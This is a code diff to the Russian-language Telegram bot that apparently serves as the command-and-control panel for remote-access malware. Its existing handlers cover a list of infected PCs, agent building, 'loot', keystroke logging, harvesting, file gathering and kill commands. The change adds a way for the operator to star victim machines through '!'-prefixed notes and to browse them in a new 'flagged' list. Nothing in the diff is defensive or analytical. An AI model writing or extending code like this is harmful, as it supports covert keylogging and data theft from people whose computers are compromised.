@@ -71,7 +71,8 @@ class Bot:
 
     def menu(self) -> InlineKeyboardMarkup:
         return InlineKeyboardMarkup(inline_keyboard=[
-            [btn("🖥 Список ПК", "list:0"), btn("📊 Статус", "status_cb")],
+            [btn("🖥 Список ПК", "list:0"), btn("⭐ Помеченные", "flagged:0")],
+            [btn("📊 Статус", "status_cb")],
             [btn("📦 Собрать агент", "build"), btn("🗃 Добыча", "loot_all")],
             [btn("🧩 Модули", "mods_all")],
         ])
@@ -668,6 +669,14 @@ class Bot:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "keys", label="⌨️ лог клавиш")
 
+    async def cb_flagged(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        rows = await store.flagged()
+        if not rows:
+            await self.say(cq, "Помеченных нет (заметка с флагом)")
+            return
+        await self.say(cq, f"⭐ {len(rows)}", reply_markup=self.agents_kb(rows, 0, len(rows)))
+
     async def cb_events(self, cq: CallbackQuery) -> None:
         await cq.answer()
         rows = await store.events(self._cid(cq))
@@ -986,9 +995,11 @@ class Bot:
         if not agent_id:
             await msg.answer("Открой ПК: /menu")
             return
-        await store.set_note(agent_id, msg.text[:200], "")
+        flag = "⭐" if msg.text.strip().startswith("!") else ""
+        await store.set_note(agent_id, msg.text.lstrip("!")[:200], flag)
         ACTIVE["mode"] = None
-        await msg.answer(f"📝 Заметка: {html.escape(msg.text[:200]) or '(стёрта)'}")
+        await msg.answer(f"📝 Заметка: {html.escape(msg.text.lstrip('!')[:200]) or '(стёрта)'}" +
+                         ("  ⭐" if flag else ""))
 
     async def on_kill(self, msg: Message) -> None:
         if msg.text is None:
@@ -1132,6 +1143,7 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("harvest:"))(bot.cb_harvest)
     r.callback_query(F.data.startswith("loot:"))(bot.cb_loot_pc)
     r.callback_query(F.data.startswith("events:"))(bot.cb_events)
+    r.callback_query(F.data.startswith("flagged:"))(bot.cb_flagged)
     r.callback_query(F.data.startswith("files:"))(bot.cb_files)
     r.callback_query(F.data.startswith("gather:"))(bot.cb_gather)
     r.callback_query(F.data.startswith("sys:"))(bot.cb_sys)
